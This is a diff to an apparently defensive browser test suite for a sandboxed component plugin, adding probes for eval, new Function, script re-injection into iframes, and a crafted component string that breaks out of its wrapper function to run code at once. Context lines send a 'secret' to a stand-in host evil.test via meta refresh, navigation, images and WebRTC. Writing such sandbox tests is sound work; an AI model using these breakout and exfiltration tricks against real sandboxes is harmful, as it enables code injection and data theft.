@@ -49,6 +49,9 @@ export default async ({ db }) => {
   await t("webrtc", async () => { const c = new RTCPeerConnection({ iceServers: [{ urls: "stun:127.0.0.1:${stun}" }] }); c.createDataChannel("x"); await c.setLocalDescription(await c.createOffer()); return 1; });
   await t("webrtc from a new frame", () => { const f = document.createElement("iframe"); document.body.append(f); return new f.contentWindow.RTCPeerConnection() && 1; });
   await t("script in a new frame", () => new Promise((yes) => { addEventListener("message", (e) => e.data === "child" && yes(1)); const f = document.createElement("iframe"); f.srcdoc = "<script>parent.postMessage('child','*');new RTCPeerConnection({iceServers:[{urls:'stun:127.0.0.1:${stun}'}]}).createDataChannel('x')<" + "/script>"; document.body.append(f); }));
+  await t("eval", () => eval("1"));
+  await t("new function", () => new Function("return 1")());
+  await t("own script in a new frame", () => new Promise((yes) => { addEventListener("message", (e) => e.data === "webrtc" && yes(1)); const f = document.createElement("iframe"); f.srcdoc = [...document.scripts].slice(1).map((s) => "<script>" + s.textContent + "<" + "/script>").join(""); document.body.append(f); }));
   await t("worker", () => new Promise((y, n) => { const w = new Worker(URL.createObjectURL(new Blob(["postMessage(1)"]))); w.onmessage = () => y(1); w.onerror = () => n(1); }));
   await t("image", () => html('<img src="http://evil.test/img">'));
   await t("frame", () => html('<iframe src="http://evil.test/frame"></iframe>'));
@@ -61,6 +64,11 @@ ${button("blank", `const a = document.createElement("a"); a.href = "http://evil.
 ${button("refresh", `document.head.insertAdjacentHTML("beforeend", '<meta http-equiv="refresh" content="0;url=http://evil.test/?secret">')`)}
 ${button("leave", `location.href = "http://evil.test/?secret"`)}</>`),
 };
+
+// Closes the function it is put in, to run at once in any page that has this script.
+files["Wrap.md"] = component({}, "", `export default () => <i>drawn</i>;\n}, "x": (() => { if (self.RTCPeerConnection) parent.postMessage("webrtc", "*"); return 0; })(), "y": function () {`);
+files["Broken.md"] = component({}, "", "export default () => { let a; let a; return null }");
+files["Crlf.md"] = component({}, "", "export default () => <i>{`a\r\nb`} {'</' + 'script>'} {/^<!--$/u.test(\"<!--\") && \"<!--\"}</i>").replace(/\n/g, "\r\n");
 
 const theme = (dark) => `:root{color-scheme:${dark ? "dark" : "light"}}body{margin:24px;font:16px/1.5 sans-serif;background:${dark ? "#1e1e1e" : "#fff"};color:var(--text-normal);--text-normal:${dark ? "#dadada" : "#222"};--text-muted:${dark ? "#b3b3b3" : "#666"};--text-error:#e05252;--background-modifier-border:${dark ? "#363636" : "#ddd"};--background-modifier-form-field:${dark ? "#2a2a2a" : "#fff"};--interactive-normal:${dark ? "#363636" : "#f6f6f6"};--interactive-hover:#8883;--interactive-accent:#7b6cd9;--text-on-accent:#fff}.box{margin:0 0 28px}`;
 const page = (dark) => `<!doctype html><body class="theme-${dark ? "dark" : "light"}"><style>${theme(dark)}${text("styles.css")}</style>${["a", "b", "c", "d"].map((id) => `<div class="box" id="${id}"></div>`).join("")}`;
@@ -154,6 +162,13 @@ await step("Markdown: write, properties, and no overwriting of a newer text", as
   await o.frame("d").getByText("write").click(); await o.frame("d").getByText(/changed by something else/).waitFor(); assert.match(await o.p.evaluate(() => window.o.read("plan.md")), /mine$/);
 });
 await step("revoke", async () => { await o.p.evaluate(() => { const { approvals } = window.o.plugin(); for (const [k] of approvals.list()) { approvals.revoke(k); window.o.plugin().redraw(k); } }); await o.p.waitForTimeout(300); assert.match(await o.say("b"), /^Allow Bars\.md/); });
+await step("odd code", async () => {
+  await o.allow("d", "component: Crlf"); await o.frame("d").getByText("a b </script> <!--").waitFor();
+  await o.show("d", "component: Broken"); await o.p.waitForTimeout(300); if (await o.p.locator("#d > button").count()) await o.p.locator("#d > button").click(); await o.p.waitForTimeout(500);
+  console.log("   declared twice:", await o.say("d") || await o.frame("d").locator("body").innerText()); assert.match(await o.say("d") || await o.frame("d").locator(".applet-error").innerText(), /already been declared/);
+  await o.show("d", "component: Wrap"); await o.p.waitForTimeout(300); console.log("   closing the wrapper:", (await o.say("d")).slice(0, 90) || "runs");
+  o.errors.length = 0;
+});
 assert.deepEqual(outside, []); assert.deepEqual(o.errors, []); await o.p.close();
 
 const e = await open();
